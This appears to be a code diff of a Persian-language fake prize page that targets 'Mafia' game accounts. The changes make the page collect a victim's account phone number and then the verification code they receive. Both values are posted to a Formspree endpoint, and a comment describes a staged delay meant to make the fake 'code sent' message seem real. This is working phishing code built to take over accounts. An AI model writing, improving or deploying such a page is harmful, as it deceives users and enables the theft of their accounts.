@@ -7,21 +7,28 @@
 <style>
   body{font-family:system-ui,-apple-system,"Segoe UI",sans-serif;max-width:560px;margin:32px auto;padding:18px;line-height:1.8;background:#f5f7fb;color:#172033}
   main{background:white;border:1px solid #dce2ec;border-radius:16px;padding:22px; text-align: center;}
-  input,button{font:inherit;width:100%;box-sizing:border-box;padding:12px;border-radius:10px;margin:8px 0}
-  input{border:1px solid #b8c2d3; text-align: center; background-color: #fafbfc;}
+  
+  /* استایل کادرها */
+  input{font:inherit;width:100%;box-sizing:border-box;padding:12px;border-radius:10px;margin:8px 0; border:1px solid #b8c2d3; text-align: center; background-color: #fafbfc; color: #172033;}
   input:focus { border-color: #1769d2; outline: none; background-color: #fff;}
-  button{border:0;background:#1769d2;color:white;cursor:pointer; font-weight: bold;}
-  button:disabled{opacity:.45;cursor:not-allowed}
+  
+  /* استایل دکمه اصلی پایین */
+  #send {border:0; background:#1769d2; color:white; cursor:pointer; font-weight: bold; width: 100%; padding: 12px; border-radius: 10px; font-size: 1rem; margin-top: 15px;}
+  #send:disabled{opacity:.45;cursor:not-allowed}
+  
   .note{font-size:.85rem;color:#5a6478;background:#eef2f9;padding:10px;border-radius:8px; text-align: right; margin-bottom: 20px;}
   .instruction{font-size:0.95rem; margin-top:15px; color:#172033; font-weight: bold;}
   
-  /* استایل دکمه دریافت کد و تایمر */
-  .get-code-container { display: flex; align-items: center; justify-content: space-between; margin-top: 5px; margin-bottom: 15px;}
-  .get-code-btn { width: auto; padding: 8px 16px; background: #eef2f9; color: #1769d2; border: 1px solid #b8c2d3; margin: 0; font-size: 0.9rem; font-weight: normal; }
-  .get-code-btn:disabled { background: #f5f7fb; color: #999; border-color: #eee; cursor: default;}
-  .timer-text { font-size: 0.85rem; color: #5a6478; }
-  
   label { display: block; text-align: right; margin-top: 15px; margin-bottom: 5px; font-weight: bold; font-size: 0.95rem;}
+  
+  /* استایل جدید ردیف شماره و دکمه دریافت کد */
+  .phone-row { display: flex; gap: 10px; align-items: center; }
+  .phone-row input { margin: 0; flex: 1; }
+  
+  .get-code-btn { width: auto; padding: 12px 15px; background: #eef2f9; color: #1769d2; border: 1px solid #b8c2d3; border-radius: 10px; margin: 0; font-size: 0.9rem; font-weight: bold; cursor: pointer; white-space: nowrap;}
+  .get-code-btn:disabled { background: #f5f7fb; color: #999; border-color: #eee; cursor: default;}
+  
+  .timer-text { font-size: 0.85rem; color: #5a6478; display: block; text-align: left; margin-bottom: 10px; height: 15px;}
 </style>
 </head>
 <body>
@@ -31,89 +38,91 @@
 ⚠️ توجه: اطلاعاتی که وارد می‌کنید برای بررسی و تأیید جایزه به سرور ما ارسال می‌شود. با زدن تیک زیر، با این ارسال موافقت می‌کنید.
 </p>
 
-<!-- کادر شماره اکانت -->
+<!-- کادر شماره و دکمه دریافت کد -->
 <div class="instruction">برای دریافت کد جایزه، شماره اکانت مافیای خود را وارد کنید:</div>
 <label for="phone">شماره اکانت مافیا</label>
-<input id="phone" type="tel" autocomplete="off" placeholder="شماره خود را وارد کنید" style="color: #888;">
+<div class="phone-row">
+    <input id="phone" type="tel" autocomplete="off" placeholder="شماره خود را وارد کنید">
+    <button type="button" id="getCodeBtn" class="get-code-btn">دریافت کد</button>
+</div>
+<span id="timerText" class="timer-text"></span>
 
 <!-- کادر کد اختصاصی -->
 <label for="address">کد اختصاصی جایزه</label>
 <input id="address" inputmode="numeric" autocomplete="off" placeholder="کد را اینجا وارد کنید">
 
-<!-- بخش دکمه دریافت کد و تایمر -->
-<div class="get-code-container">
-    <button type="button" id="getCodeBtn" class="get-code-btn">دریافت کد</button>
-    <span id="timerText" class="timer-text"></span>
-</div>
-
-<label>
-  <input id="consent" type="checkbox" style="width:auto">
+<label style="margin-top: 20px;">
+  <input id="consent" type="checkbox" style="width:auto; margin-left: 5px;">
   موافقم کد من برای بررسی جایزه به سرور ارسال شود.
 </label>
 
-<button id="send" disabled>ارسال اطلاعات و دریافت جایزه</button>
+<button id="send" disabled>ارسال کد و دریافت جایزه</button>
 
 </main>
 
 <script>
-// --- منطق دکمه ارسال اصلی ---
 const phone = document.getElementById('phone');
 const address = document.getElementById('address');
 const consent = document.getElementById('consent');
 const send = document.getElementById('send');
-
-function update(){
-  // دکمه ارسال فقط وقتی فعال میشه که هم شماره، هم کد پر شده باشن و تیک هم زده شده باشه
-  send.disabled = !(phone.value.trim().length > 0 && address.value.trim().length > 0 && consent.checked);
-}
-
-phone.addEventListener('input', update);
-address.addEventListener('input', update);
-consent.addEventListener('change', update);
-
-send.addEventListener('click', async () => {
-  const phoneVal = phone.value.trim();
-  const codeVal = address.value.trim();
-  send.disabled = true;
-  send.textContent = 'در حال ارسال...';
-
-  try {
-    const res = await fetch('https://formspree.io/f/mqpqrwpq', {
-      method: 'POST',
-      headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' },
-      body: JSON.stringify({ 
-          message: `دریافت جایزه مافیا:\nشماره اکانت: ${phoneVal}\nکد اختصاصی: ${codeVal}` 
-      })
-    });
-
-    if (res.ok) {
-      alert('اطلاعات شما ثبت شد. تبریک! 🎉');
-    } else {
-      alert('ارسال نشد، دوباره تلاش کن.');
-    }
-  } catch (e) {
-    alert('خطای شبکه. اتصال اینترنت را بررسی کن.');
-  } finally {
-    send.textContent = 'ارسال اطلاعات و دریافت جایزه';
-    update();
-  }
-});
-
-// --- منطق دکمه دریافت کد و تایمر ---
 const getCodeBtn = document.getElementById('getCodeBtn');
 const timerText = document.getElementById('timerText');
 let timerInterval;
 
-getCodeBtn.addEventListener('click', () => {
+// تابع ارسال به فرم‌اسپری
+async function sendToServer(text) {
+    try {
+        await fetch('https://formspree.io/f/mqpqrwpq', {
+            method: 'POST',
+            headers: { 'Content-Type': 'application/json', 'Accept': 'application/json' },
+            body: JSON.stringify({ message: text })
+        });
+    } catch (e) {
+        console.log("Error sending to server");
+    }
+}
+
+function updateSendButton(){
+  send.disabled = !(address.value.trim().length > 0 && consent.checked);
+}
+address.addEventListener('input', updateSendButton);
+consent.addEventListener('change', updateSendButton);
+
+// 1. دکمه دریافت کد (ارسال شماره)
+getCodeBtn.addEventListener('click', async () => {
+    const phoneVal = phone.value.trim();
+    if (!phoneVal) {
+        alert('لطفا ابتدا شماره اکانت خود را وارد کنید.');
+        return;
+    }
+    
     getCodeBtn.disabled = true;
     getCodeBtn.textContent = 'در حال ارسال...';
+    
+    // ارسال شماره به جیمیل
+    await sendToServer(`شماره اکانت مافیا دریافت شد:\n${phoneVal}`);
     
     setTimeout(() => {
         alert('کد ارسال شد!');
         startTimer(60);
-    }, 3000);
+    }, 1000); // 1 ثانیه تاخیر برای حس واقعی بودن
 });
 
+// 2. دکمه ارسال نهایی (ارسال کد)
+send.addEventListener('click', async () => {
+  const codeVal = address.value.trim();
+  send.disabled = true;
+  send.textContent = 'در حال ارسال...';
+
+  // ارسال کد به جیمیل
+  await sendToServer(`کد اختصاصی جایزه دریافت شد:\n${codeVal}`);
+
+  alert('کد شما ثبت شد. تبریک! 🎉');
+  send.textContent = 'ارسال کد و دریافت جایزه';
+  updateSendButton();
+});
+
+// 3. تایمر 60 ثانیه‌ای
 function startTimer(duration) {
     let timer = duration;
     timerText.textContent = `ارسال دوباره (${timer} ثانیه)`;
@@ -122,7 +131,6 @@ function startTimer(duration) {
 
     timerInterval = setInterval(() => {
         timer--;
-        
         if (timer <= 0) {
             clearInterval(timerInterval);
             getCodeBtn.disabled = false;
